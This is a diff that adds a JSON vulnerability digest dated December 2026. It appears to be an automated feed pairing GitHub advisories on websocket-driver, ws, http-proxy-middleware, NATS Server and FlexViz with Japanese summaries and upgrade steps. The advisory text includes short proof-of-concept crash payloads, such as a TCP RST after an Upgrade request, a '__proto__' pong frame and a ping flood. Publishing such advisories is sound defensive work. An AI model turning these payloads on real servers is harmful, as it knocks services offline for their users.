@@ -1,0 +1,2421 @@
+{
+  "version": 2,
+  "date": "2026-12-02",
+  "overview": "本日検知した脆弱性にCISA KEV掲載（悪用確認済み）のものはありません。最も注意すべきは、WebSocketライブラリ websocket-driver の npm 版・RubyGems 版で見つかった CVSS 9.1（Critical）の脆弱性で、認証なしのリモート攻撃者が短いバイト列を送るだけでメッセージ破損やサーバークラッシュを起こせます。同ライブラリには他にもメモリ枯渇やクラッシュを起こす脆弱性が複数公開されており、ws や http-proxy-middleware、NATS Server でも認証なしの DoS が報告されています。また node-forge の RSA 署名偽造、Symfony の X.509 認証なりすまし・認証情報の漏えい・任意ファイル参照、医療向け OSS の Bahmni-Core のパストラバーサルと SQL インジェクションも、該当する環境では早めの更新が必要です。",
+  "entries": [
+    {
+      "key": "CVE-2026-140016",
+      "cves": [
+        "CVE-2026-140016"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-pf93-24xc-xgxc",
+          "source": "ghsa",
+          "title": "websocket-driver: Message corruption and denial of service triggered by crafted client message",
+          "description": "### Summary An unauthenticated remote client can trigger message corruption and denial of service by starting a draft75 or draft76 WebSocket connection and sending a brief sequence of bytes. The byte sequence is parsed incorrectly and can lead to duplicate messages or server crash. ### Details The `websocket-driver` library supports earlier versions of the WebSocket protocol from before the RFC was standardised, particularly the `draft75` and `draft76` versions. There is a bug in the parsing of messages in these versions that can lead to the server duplicating received messages or crashing when a client sends a specific sequence of bytes over a connection being handled by this parser. No special conditions are required and the input message that triggers this behaviour is very short, so an attacker can easily crash a remote server. To mitigate this, the parser bug has been fixed, and support for draft protocol versions has been disabled by default. Servers wanting to continue to support these versions need to pass the option `allow_drafts: true` when creating a driver instance. ### Proof of concept Given a server using `websocket-driver` to handle WebSocket connections: ```rb require 'eventmachine' require 'websocket/driver' module Connection def initialize @driver = WebSocket::Driver.server(self) @driver.on(:connect) { |ev| @driver.start if WebSocket::Driver.websocket? @driver.env } @driver.on(:close) { |ev| close_connection_after_writing } @driver.on(:message) { |ev| p [:ms…",
+          "severity": "critical",
+          "cvss": 9.1,
+          "cves": [
+            "CVE-2026-140016"
+          ],
+          "products": [
+            "rubygems:websocket-driver"
+          ],
+          "published": "2026-12-01T18:21:15Z",
+          "url": "https://github.com/advisories/GHSA-pf93-24xc-xgxc",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "rubygems",
+                "name": "websocket-driver",
+                "vulnerable": "< 0.9.0",
+                "patched": "0.9.0"
+              }
+            ],
+            "cwes": [
+              "CWE-248",
+              "CWE-456"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "websocket-driver(Ruby) 細工メッセージによる破損とDoS",
+        "summary_ja": "draft75/draft76 の WebSocket 接続で短いバイト列を送るとパーサーが誤動作し、メッセージの重複やサーバーのクラッシュが起きます。認証なしのリモートの攻撃者が容易に悪用でき、CVSS は 9.1 です。",
+        "affected_ja": "RubyGems の websocket-driver 0.9.0 未満",
+        "action_ja": "websocket-driver 0.9.0 以上へ更新してください。0.9.0 以降は draft プロトコルが既定で無効化されており、必要な場合のみ allow_drafts: true を指定します。",
+        "priority": "緊急",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140004",
+      "cves": [
+        "CVE-2026-140004"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-v36f-rjg3-3v46",
+          "source": "ghsa",
+          "title": "websocket-driver: Message corruption and denial of service triggered by crafted client message",
+          "description": "### Summary An unauthenticated remote client can trigger message corruption and denial of service by starting a draft75 or draft76 WebSocket connection and sending a brief sequence of bytes. The byte sequence is parsed incorrectly and can lead to duplicate messages or server crash. ### Details The `websocket-driver` library supports earlier versions of the WebSocket protocol from before the RFC was standardised, particularly the `draft75` and `draft76` versions. There is a bug in the parsing of messages in these versions that can lead to the server duplicating received messages or crashing when a client sends a specific sequence of bytes over a connection being handled by this parser. No special conditions are required and the input message that triggers this behaviour is very short, so an attacker can easily crash a remote server. To mitigate this, the parser bug has been fixed, and support for draft protocol versions has been disabled by default. Servers wanting to continue to support these versions need to pass the option `allowDrafts: true` when creating a driver instance. ### Proof of concept Given a server using `websocket-driver` to handle WebSocket connections: ```js const net = require('net') const ws = require('websocket-driver') let server = net.createServer((conn) => { let driver = ws.server() driver.on('connect', () => { if (ws.isWebSocket(driver)) driver.start() }) driver.on('close', () => conn.end()) conn.pipe(driver.io).pipe(conn) driver.on('message', (msg) =>…",
+          "severity": "critical",
+          "cvss": 9.1,
+          "cves": [
+            "CVE-2026-140004"
+          ],
+          "products": [
+            "npm:websocket-driver"
+          ],
+          "published": "2026-12-01T18:20:33Z",
+          "url": "https://github.com/advisories/GHSA-v36f-rjg3-3v46",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "websocket-driver",
+                "vulnerable": "< 0.8.0",
+                "patched": "0.8.0"
+              }
+            ],
+            "cwes": [
+              "CWE-248",
+              "CWE-456"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "websocket-driver(npm) 細工メッセージによる破損とDoS",
+        "summary_ja": "draft75/draft76 の WebSocket 接続で短いバイト列を送るとパーサーが誤動作し、メッセージの重複やサーバーのクラッシュが起きます。認証なしのリモートの攻撃者が容易に悪用でき、CVSS は 9.1 です。",
+        "affected_ja": "npm の websocket-driver 0.8.0 未満",
+        "action_ja": "websocket-driver 0.8.0 以上へ更新してください。0.8.0 以降は draft プロトコルが既定で無効化されており、必要な場合のみ allowDrafts: true を指定します。",
+        "priority": "緊急",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-58250",
+      "cves": [
+        "CVE-2026-58250"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-3g5q-cfh2-cq67",
+          "source": "ghsa",
+          "title": "NATS Server: Denial of service via repeated pre-authentication leafnode INFO messages",
+          "description": "### Background NATS.io is a high performance open source pub-sub distributed communication technology, built for the cloud, on-premise, IoT and edge computing. The NATS Server supports leafnode connections between servers. ### Problem Description An unauthenticated peer with network access to a leafnode listener with compression enabled could crash the server during the pre-authentication leafnode handshake. The issue occurs after repeated leafnode `INFO` protocol messages before a leafnode connection had completed authentication and account setup. Certain state expected later in the handshake could be nil and then later dereferenced, causing a process panic. ### Affected Versions Versions v2.12.7, v2.11.16 and below are vulnerable. The issue is fixed in v2.12.8 and v2.11.17. ### Workarounds Disabling leafnode compression can mitigate the issue until fixed versions are deployed. ### Resources * GHSA advisory: * Credit: Koda Reef",
+          "severity": "high",
+          "cvss": 8.6,
+          "cves": [
+            "CVE-2026-58250"
+          ],
+          "products": [
+            "go:github.com/nats-io/nats-server/v2",
+            "go:github.com/nats-io/nats-server/v2"
+          ],
+          "published": "2026-12-01T21:20:07Z",
+          "url": "https://github.com/advisories/GHSA-3g5q-cfh2-cq67",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "go",
+                "name": "github.com/nats-io/nats-server/v2",
+                "vulnerable": "< 2.11.17",
+                "patched": "2.11.17"
+              },
+              {
+                "ecosystem": "go",
+                "name": "github.com/nats-io/nats-server/v2",
+                "vulnerable": ">= 2.12.0-RC.1, < 2.12.8",
+                "patched": "2.12.8"
+              }
+            ],
+            "cwes": [
+              "CWE-476"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "NATS Server leafnode認証前INFO送信によるDoS",
+        "summary_ja": "圧縮を有効にした leafnode リスナーに対し、認証前のハンドシェイク中に INFO メッセージを繰り返し送ると、nil 参照でプロセスがパニックします。認証なしでネットワーク到達可能な攻撃者がサーバーを停止させられます。",
+        "affected_ja": "NATS Server 2.11.16 以前（2.11 系）、および 2.12.0-RC.1 から 2.12.7 まで",
+        "action_ja": "2.11.17 または 2.12.8 へ更新してください。暫定策として leafnode の圧縮を無効にすると回避できます。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "GHSA-f858-585q-v7xp",
+      "cves": [],
+      "sources": [
+        {
+          "id": "GHSA-f858-585q-v7xp",
+          "source": "ghsa",
+          "title": "FlexViz: Cross-site scripting through a map style in a shared or imported dashboard spec",
+          "description": "### Impact FlexViz 0.1.0b1 to 0.1.0b4 load plotly.js 3.0.0, which bundles maplibre-gl 4.7.1. This maplibre-gl version has CVE-2026-85061: its attribution sanitizer can let an HTML event handler through. FlexViz passes the layout of each figure in a spec to Plotly unchanged. A crafted spec with a map figure can set an inline map style whose source attribution holds HTML. When a person opens such a spec, for example through a `/view` share URL or the Import button, script runs in their browser on the origin of the FlexViz server. No click is necessary. The FlexViz server has no authentication. So the script can query the data sources registered on that server and send the results elsewhere. The attacker only needs the victim to open a link to a FlexViz server that the victim can reach, also on localhost or a trusted network. ### Patches FlexViz 0.1.0b5 loads plotly.js 4.1.1, which bundles maplibre-gl 6.9.0 with the fix. Upgrade to 0.1.0b5 or later. ### Workarounds ```py pip install flexviz==0.1.0b5 ``` A more recent version can be used as well.",
+          "severity": "high",
+          "cvss": 8.2,
+          "cves": [],
+          "products": [
+            "pip:flexviz"
+          ],
+          "published": "2026-12-01T17:41:14Z",
+          "url": "https://github.com/advisories/GHSA-f858-585q-v7xp",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "pip",
+                "name": "flexviz",
+                "vulnerable": ">= 0.1.0b1, <= 0.1.0b4",
+                "patched": "0.1.0b5"
+              }
+            ],
+            "cwes": [
+              "CWE-79",
+              "CWE-1395"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "FlexViz 共有・インポートされたスペックでXSS",
+        "summary_ja": "同梱の plotly.js が使う maplibre-gl の既知の問題（CVE-2026-85061）により、細工したマップスタイルを含むスペックを開くと、クリック不要でブラウザ上でスクリプトが実行されます。FlexViz サーバーは認証がなく、登録済みデータソースへの問い合わせや結果の外部送信が可能です。",
+        "affected_ja": "pip の flexviz 0.1.0b1 から 0.1.0b4 まで",
+        "action_ja": "flexviz 0.1.0b5 以降へ更新してください。信頼できない共有リンクやスペックは開かないでください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140015",
+      "cves": [
+        "CVE-2026-140015"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-7c6x-34q5-4g2j",
+          "source": "ghsa",
+          "title": "websocket-driver: Memory exhaustion triggered by buffering of data received after socket is closed",
+          "description": "### Summary A WebSocket server implemented using `websocket-driver` can be made to buffer data in memory indefinitely by a client that connects, sends a single close frame, and then leaves its side of the connection open while it continues to send more data over the connection. ### Details When used as documented, a server handles WebSocket connections by piping all bytes received over a TCP socket into the `driver` object provided by this library. On receipt of a WebSocket close frame, the driver emits a `close` event, which the caller should handle by closing the TCP socket. However, since TCP allows sockets to remain half-open, the client can keep its side of the socket open and keep sending data. Due to the state the driver enters after the `close` event, this data will be buffered in memory but never consumed by the parser. An attacker can exploit this by sending an indefinite stream of bytes over the socket until it causes the server to run out of memory. This has been mitigated by destroying the buffer when the socket undergoes any failure event, including an explicit close. The buffer is dereferenced and no further data will be added to it, and it should eventually be garbage collected along with the rest of the connection objects. ### Impact A server using `websocket-driver` can be made to run out of memory and crash by an unauthenticated remote attacker by sending sufficient data over a single socket.",
+          "severity": "high",
+          "cvss": 7.5,
+          "cves": [
+            "CVE-2026-140015"
+          ],
+          "products": [
+            "rubygems:websocket-driver"
+          ],
+          "published": "2026-12-01T19:12:57Z",
+          "url": "https://github.com/advisories/GHSA-7c6x-34q5-4g2j",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "rubygems",
+                "name": "websocket-driver",
+                "vulnerable": "< 0.9.1",
+                "patched": "0.9.1"
+              }
+            ],
+            "cwes": [
+              "CWE-770"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "websocket-driver(Ruby) 切断後データ蓄積によるメモリ枯渇",
+        "summary_ja": "クライアントが close フレームを送った後も TCP 接続を開いたままデータを送り続けると、ドライバーがそのデータをメモリに溜め続け、メモリ不足でサーバーが停止します。認証なしのリモートの攻撃者が悪用できます。",
+        "affected_ja": "RubyGems の websocket-driver 0.9.1 未満",
+        "action_ja": "websocket-driver 0.9.1 以上へ更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140001",
+      "cves": [
+        "CVE-2026-140001"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-7487-9gcw-9w8w",
+          "source": "ghsa",
+          "title": "websocket-driver: Memory exhaustion triggered by buffering of zero-length fragmented frames",
+          "description": "### Summary A server accepting WebSocket connections using `websocket-driver` can be made to run out of memory by a client sending an indefinite stream of zero-length fragmented message frames. ### Details The WebSocket protocol allows messages to be delivered as a series of \"fragment\" frames. `websocket-driver` buffers all the individual fragments it receives and then concatenates them all when the final fragment is received. By sending a stream of zero-length fragment frames, a client can make the driver store a growing array of zero-length `Buffer` objects in memory, eventually causing it to run out of heap space. This has been mitigated by discarding zero-length fragments when buffering, and by concatenating all received buffers when the number received reaches a certain amount, specifically 1,000,000. websocket-driver does not concatenate buffers on every received frame as this would result in O(n²) time to process a series of frame fragments, as all the data received so far would need to be copied for each new fragment. websocket-driver now compacts the buffer _only if it hits a certain size_ to avoid the buffer array becoming too large. ### Impact A WebSocket server can be made to run out of memory and crash by an unauthenticated remote attacker opening a single connection and sending an indefinite stream of message fragments over it.",
+          "severity": "high",
+          "cvss": 7.5,
+          "cves": [
+            "CVE-2026-140001"
+          ],
+          "products": [
+            "npm:websocket-driver"
+          ],
+          "published": "2026-12-01T19:12:33Z",
+          "url": "https://github.com/advisories/GHSA-7487-9gcw-9w8w",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "websocket-driver",
+                "vulnerable": "< 0.8.1",
+                "patched": "0.8.1"
+              }
+            ],
+            "cwes": [
+              "CWE-400",
+              "CWE-770"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "websocket-driver(npm) 長さ0断片フレームでメモリ枯渇",
+        "summary_ja": "長さ0のフラグメントフレームを延々と送ると、ドライバーが空のバッファを配列に溜め続け、ヒープが枯渇してサーバーがクラッシュします。1接続だけで認証なしに悪用できます。",
+        "affected_ja": "npm の websocket-driver 0.8.1 未満",
+        "action_ja": "websocket-driver 0.8.1 以上へ更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140002",
+      "cves": [
+        "CVE-2026-140002"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-v674-7268-hvqh",
+          "source": "ghsa",
+          "title": "websocket-driver: Memory exhaustion triggered by buffering of data received after socket is closed",
+          "description": "### Summary A WebSocket server implemented using `websocket-driver` can be made to buffer data in memory indefinitely by a client that connects, sends a single close frame, and then leaves its side of the connection open while it continues to send more data over the connection. ### Details When used as documented, a server handles WebSocket connections by piping all bytes received over a TCP socket into the `driver` object provided by this library. On receipt of a WebSocket close frame, the driver emits a `close` event, which the caller should handle by closing the TCP socket. However, since TCP allows sockets to remain half-open, the client can keep its side of the socket open and keep sending data. Due to the state the driver enters after the `close` event, this data will be buffered in memory but never consumed by the parser. An attacker can exploit this by sending an indefinite stream of bytes over the socket until it causes the server to run out of memory. This has been mitigated by destroying the buffer when the socket undergoes any failure event, including an explicit close. The buffer is dereferenced and no further data will be added to it, and it should eventually be garbage collected along with the rest of the connection objects. ### Proof of concept Given a server accepting WebSocket connections using `websocket-driver`: ```js const net = require(\"net\") const websocket = require(\"websocket-driver\") const server = net.createServer((connection) => { let driver = webs…",
+          "severity": "high",
+          "cvss": 7.5,
+          "cves": [
+            "CVE-2026-140002"
+          ],
+          "products": [
+            "npm:websocket-driver"
+          ],
+          "published": "2026-12-01T19:10:56Z",
+          "url": "https://github.com/advisories/GHSA-v674-7268-hvqh",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "websocket-driver",
+                "vulnerable": "< 0.8.1",
+                "patched": "0.8.1"
+              }
+            ],
+            "cwes": [
+              "CWE-770"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "websocket-driver(npm) 切断後データ蓄積によるメモリ枯渇",
+        "summary_ja": "クライアントが close フレームを送った後も TCP 接続を開いたままデータを送り続けると、ドライバーがそのデータをメモリに溜め続け、メモリ不足でサーバーが停止します。認証なしのリモートの攻撃者が悪用できます。",
+        "affected_ja": "npm の websocket-driver 0.8.1 未満",
+        "action_ja": "websocket-driver 0.8.1 以上へ更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140102",
+      "cves": [
+        "CVE-2026-140102"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-hvp5-3mrg-q5hg",
+          "source": "ghsa",
+          "title": "http-proxy-middleware: Unauthenticated remote gateway crash via an `Upgrade` request to a path outside `pathFilter` followed by a TCP RST (ws: true)",
+          "description": "### Proof of concept 1. run `gateway.js` ```js import http from \"http\"; import { createProxyMiddleware } from \"http-proxy-middleware\"; const neverTrigger = () => console.log(\"neverTrigger\"); const proxy = createProxyMiddleware({ target: \"http://example.com\", pathFilter: \"/ws\", ws: true, on: { error: neverTrigger } }); const server = http.createServer((req, res) => proxy( req, res, () => res.writeHead(404).end() )); server.on(\"upgrade\", proxy.upgrade); server.on(\"error\", neverTrigger); server.on(\"clientError\", neverTrigger); server.listen(5056, \"127.0.0.1\"); ``` 2. run `client.js` ```js import net from \"net\"; const socket = net.connect(5056, \"127.0.0.1\", () => { socket.write(\"GET / HTTP/1.1\\r\\nHost: 127.0.0.1\\r\\nConnection: Upgrade\\r\\nUpgrade: websocket\\r\\n\\r\\n\"); setTimeout(() => socket.resetAndDestroy(), 100); }); ``` 3. gateway process crash ``` node:events:505 throw er; // Unhandled 'error' event ^ Error: read ECONNRESET at TCP.onStreamRead (node:internal/stream_base_commons:221:20) Emitted 'error' event on Socket instance at: at emitErrorNT (node:internal/streams/destroy:170:8) at emitErrorCloseNT (node:internal/streams/destroy:129:3) at process.processTicksAndRejections (node:internal/process/task_queues:90:21) { errno: -54, code: 'ECONNRESET', syscall: 'read' } Node.js v24.22.3 ``` ### Impact A remote unauthenticated attacker can crash the whole gateway process with a single `Upgrade` request and a TCP RST, even when `on.error` and the server's `error` and `clientError`…",
+          "severity": "high",
+          "cvss": 7.5,
+          "cves": [
+            "CVE-2026-140102"
+          ],
+          "products": [
+            "npm:http-proxy-middleware",
+            "npm:http-proxy-middleware",
+            "npm:http-proxy-middleware"
+          ],
+          "published": "2026-12-01T18:41:09Z",
+          "url": "https://github.com/advisories/GHSA-hvp5-3mrg-q5hg",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "http-proxy-middleware",
+                "vulnerable": ">= 0.8.0, < 2.0.12",
+                "patched": "2.0.12"
+              },
+              {
+                "ecosystem": "npm",
+                "name": "http-proxy-middleware",
+                "vulnerable": ">= 3.0.0-beta.0, < 3.0.11",
+                "patched": "3.0.11"
+              },
+              {
+                "ecosystem": "npm",
+                "name": "http-proxy-middleware",
+                "vulnerable": ">= 4.0.0-beta.0, < 4.2.2",
+                "patched": "4.2.2"
+              }
+            ],
+            "cwes": [
+              "CWE-248"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "http-proxy-middleware Upgrade要求とRSTでゲートウェイ停止",
+        "summary_ja": "ws: true を設定し pathFilter 外のパスへ Upgrade 要求を送った後に TCP RST を送ると、未処理の error イベントでゲートウェイのプロセス全体がクラッシュします。on.error や server の error ハンドラを設定していても防げず、認証なしのリモートの攻撃者が悪用できます。",
+        "affected_ja": "npm の http-proxy-middleware 0.8.0 以上 2.0.12 未満、3.0.0-beta.0 以上 3.0.11 未満、4.0.0-beta.0 以上 4.2.2 未満",
+        "action_ja": "2.0.12、3.0.11、4.2.2 のうち使用中の系統の修正版へ更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140003",
+      "cves": [
+        "CVE-2026-140003"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-c4gv-fww2-jp3r",
+          "source": "ghsa",
+          "title": "websocket-driver: Denial of service triggered by malformed Sec-WebSocket-Key1 header",
+          "description": "### Summary An unauthenticated remote client can trigger an instant crash and denial of service by sending a WebSocket draft76 handshake with specially crafted headers. ### Details The `websocket-driver` library supports earlier versions of the WebSocket protocol from before the RFC was standardised, particularly the `draft75` and `draft76` versions. The `draft76` version's handshake involves the client sending two headers named `Sec-WebSocket-Key1` and `Sec-WebSocket-Key2`. A value is derived from each of these by extracting digits from them and dividing this value by the number of spaces in the header string. The derived values are each written into a buffer which is then hashed, and this process expects the values to fit inside 32 bits. If the values are larger than 32 bits, this triggers an exception in Node's `Buffer` module and this causes the process to crash. To mitigate this, the driver has been fixed to reject values that are too large, and support for draft protocol versions has been disabled by default. Servers wanting to continue to support these versions need to pass the option `allowDrafts: true` when creating a driver instance. ### Proof of concept Given a server using `websocket-driver` to handle WebSocket connections: ```js const net = require('net') const ws = require('websocket-driver') let server = net.createServer((conn) => { let driver = ws.server() driver.on('connect', () => { if (ws.isWebSocket(driver)) driver.start() }) driver.on('close', () => conn.…",
+          "severity": "high",
+          "cvss": 7.5,
+          "cves": [
+            "CVE-2026-140003"
+          ],
+          "products": [
+            "npm:websocket-driver"
+          ],
+          "published": "2026-12-01T18:23:50Z",
+          "url": "https://github.com/advisories/GHSA-c4gv-fww2-jp3r",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "websocket-driver",
+                "vulnerable": "< 0.8.0",
+                "patched": "0.8.0"
+              }
+            ],
+            "cwes": [
+              "CWE-248"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "websocket-driver(npm) 不正なSec-WebSocket-Key1でDoS",
+        "summary_ja": "draft76 のハンドシェイクで細工した Sec-WebSocket-Key1 ヘッダーを送ると、値が32ビットに収まらず Node の Buffer が例外を出し、プロセスが即座にクラッシュします。認証なしのリモートの攻撃者が悪用できます。",
+        "affected_ja": "npm の websocket-driver 0.8.0 未満",
+        "action_ja": "websocket-driver 0.8.0 以上へ更新してください。draft プロトコルは既定で無効化されます。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140005",
+      "cves": [
+        "CVE-2026-140005"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-9g4r-f5gq-qjrr",
+          "source": "ghsa",
+          "title": "websocket-driver: Denial of service triggered by client sending a single pong frame",
+          "description": "### Summary An unauthenticated remote client can trigger an instant crash and denial of service by sending a WebSocket pong frame with specific content. ### Details This library lets a WebSocket connection send a ping frame to the remote peer and register a callback for when the corresponding pong frame is received. These callbacks are stored in a JavaScript object and indexed on the ping message content. This means the remote peer can invoke Object properties by sending a pong frame whose payload is the name of an Object method, for example `hasOwnProperty`. If the message names a field whose value is not a function, and the local peer never sent a ping with that content, then the local peer will attempt to call a non-function value, producing an error that crashes the process on Node.js v22 and below. ### Proof of concept Given a server running `websocket-driver`: ```js const net = require('net') const ws = require('websocket-driver') let server = net.createServer((conn) => { let driver = ws.server() driver.on('connect', () => { if (ws.isWebSocket(driver)) driver.start() }) driver.on('close', () => conn.end()) conn.pipe(driver.io).pipe(conn) }) server.listen(8000) ``` A client can connect and send a single pong frame with content `__proto__`. This will cause the server to crash. ```js const net = require('net') const ws = require('websocket-driver') let driver = ws.client('ws://127.0.0.1:8000/') let tcp = net.connect(8000, '127.0.0.1') tcp.pipe(driver.io).pipe(tcp) tcp.on('…",
+          "severity": "high",
+          "cvss": 7.5,
+          "cves": [
+            "CVE-2026-140005"
+          ],
+          "products": [
+            "npm:websocket-driver"
+          ],
+          "published": "2026-12-01T18:19:11Z",
+          "url": "https://github.com/advisories/GHSA-9g4r-f5gq-qjrr",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "websocket-driver",
+                "vulnerable": "< 0.8.0",
+                "patched": "0.8.0"
+              }
+            ],
+            "cwes": [
+              "CWE-248",
+              "CWE-754"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "websocket-driver(npm) pongフレーム1つでDoS",
+        "summary_ja": "pong フレームのペイロードに __proto__ や hasOwnProperty などのオブジェクトのプロパティ名を入れると、関数でない値を呼び出そうとして、Node.js v22 以下ではプロセスがクラッシュします。認証なしのリモートの攻撃者が悪用できます。",
+        "affected_ja": "npm の websocket-driver 0.8.0 未満（Node.js v22 以下で影響）",
+        "action_ja": "websocket-driver 0.8.0 以上へ更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140011",
+      "cves": [
+        "CVE-2026-140011"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-5qm2-87xf-x3ff",
+          "source": "ghsa",
+          "title": "permessage-deflate-ruby: Memory exhaustion triggered by message decompression",
+          "description": "### Summary An unauthenticated remote client can cause a server to allocate memory with a much larger size than the message sent over the wire, potentially bypassing configured message size limits. This may cause the server to run out of memory and crash. ### Details [permessage-deflate][pmd-ruby] is used to add support for [compression extensions][pmd] to [websocket-driver][wd-ruby], [faye-websocket][fw-ruby] and other libraries based on these packages. A client with this extension activated can compress a very large message consisting of one byte repeated many times to around 1/1,000 of its original size before sending it to the server. Upon receiving such a message, the server will decompress it, and thereby allocate a buffer 1,000 times larger than the received WebSocket frame. The client may abuse this to cause the server to allocate such much that it runs out of memory and crashes. This is possible even if the client is using the most conservative possible parameters for the extension in terms of minimising `zlib` memory usage. If a `:max_length` option has been set by [websocket-driver][wd-ruby] or [faye-websocket][fw-ruby], this is not passed on to the [permessage-deflate][pmd-ruby] extension. The extension fully decompresses the received message, and only after this has happened does [websocket-driver][wd-ruby] decide whether the message is too large. To mitigate this, [permessage-deflate][pmd-ruby] has been updated to accept the `:max_length` option and enforce this…",
+          "severity": "high",
+          "cvss": 7.5,
+          "cves": [
+            "CVE-2026-140011"
+          ],
+          "products": [
+            "rubygems:permessage_deflate",
+            "rubygems:websocket-extensions",
+            "rubygems:websocket-driver"
+          ],
+          "published": "2026-12-01T18:18:31Z",
+          "url": "https://github.com/advisories/GHSA-5qm2-87xf-x3ff",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "rubygems",
+                "name": "permessage_deflate",
+                "vulnerable": "< 0.2.0",
+                "patched": "0.2.0"
+              },
+              {
+                "ecosystem": "rubygems",
+                "name": "websocket-extensions",
+                "vulnerable": "< 0.2.0",
+                "patched": "0.2.0"
+              },
+              {
+                "ecosystem": "rubygems",
+                "name": "websocket-driver",
+                "vulnerable": ">= 0.5.0, < 0.9.0",
+                "patched": "0.9.0"
+              }
+            ],
+            "cwes": [
+              "CWE-409"
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "title_ja": "permessage-deflate(Ruby) 展開時のメモリ枯渇",
+        "summary_ja": "1バイトの繰り返しを圧縮した小さなメッセージを送ると、サーバー側で約1,000倍のメモリが確保され、メモリ不足でクラッシュします。websocket-driver 側で設定した :max_length が拡張に渡されず、サイズ制限も回避されます。認証なしのリモートの攻撃者が悪用できます。",
+        "affected_ja": "RubyGems の permessage_deflate 0.2.0 未満、websocket-extensions 0.2.0 未満、websocket-driver 0.5.0 以上 0.9.0 未満",
+        "action_ja": "permessage_deflate と websocket-extensions を 0.2.0 以上、websocket-driver を 0.9.0 以上へ更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "previous": []
+    },
+    {
+      "key": "CVE-2026-140009",
+      "cves": [
+        "CVE-2026-140009"
+      ],
+      "sources": [
+        {
+          "id": "GHSA-37g9-w4hg-h9qr",
+          "source": "ghsa",
+          "title": "ws: Memory exhaustion DoS via unbounded automatic pong responses",
+          "description": "### Impact A malicious peer can flood the other peer with Ping frames while stopping reads, forcing it to buffer Pong frames that are automatically sent in response until memory is exhausted, leading to process termination due to OOM. ### Proof of concept ```js import { WebSocket, WebSocketServer } from 'ws'; const wss = new WebSocketServer({ port: 0 }, function () { const data = Buffer.alloc(125); const { port } = wss.address(); const ws = new WebSocket(`ws://localhost:${port}`); ws.on('open', function () { ws.pause(); (function ping() { ws.ping(data, function (err) { if (err) return; ping(); }); })(); }); ws.on('error', console.error); ws.on('close', function (code, reason) { console.log(`client close - code: ${code} reason: ${reason.toString()}`); }); }); wss.on('connection', function (ws) { ws.on('error', console.error); ws.on('close', function (code, reason) { console.log(`server close - code: ${code} reason: ${reason.toString()}`); }); }); ``` ### Patches The vulnerability was fixed in ws@8.23.0 (https://github.com/websockets/ws/commit/ace7248f685b10a87eff882e66c5b37fbee03d63) and backported to ws@7.5.14 (https://github.com/websockets/ws/commit/718c33c8e1ca09a01403eaddea9119b02a63ccfe), ws@6.2.7 (https://github.com/websockets/ws/commit/8a10a6ad25b04b6a02c56d7237792b7e4ade12b7), and ws@5.2.8 (https://github.com/websockets/ws/commit/560e071478550f1227271b09993caff97753f1a1). ### Workarounds In vulnerable versions, the issue can be mitigated by enforcing rate-limiting comb…",
+          "severity": "high",
+          "cvss": 7.5,
+          "cves": [
+            "CVE-2026-140009"
+          ],
+          "products": [
+            "npm:ws",
+            "npm:ws",
+            "npm:ws",
+            "npm:ws"
+          ],
+          "published": "2026-12-01T18:12:48Z",
+          "url": "https://github.com/advisories/GHSA-37g9-w4hg-h9qr",
+          "extra": {
+            "packages": [
+              {
+                "ecosystem": "npm",
+                "name": "ws",
+                "vulnerable": "< 5.2.8",
+                "patched": "5.2.8"
+              },
+              {
+                "ecosystem": "npm",
+                "name": "ws",
+                "vulnerable": ">= 6.0.0, < 6.2.7",
+                "patched": "6.2.7"
+              },
+              {
+                "ecosystem": "npm",
+                "name": "ws",
+                "vulnerable": ">= 7.0.0, < 7.5.14",
+                "patched": "7.5.14"
+              },
+              {
+                "ecosystem": "npm",
+                "name": "ws",
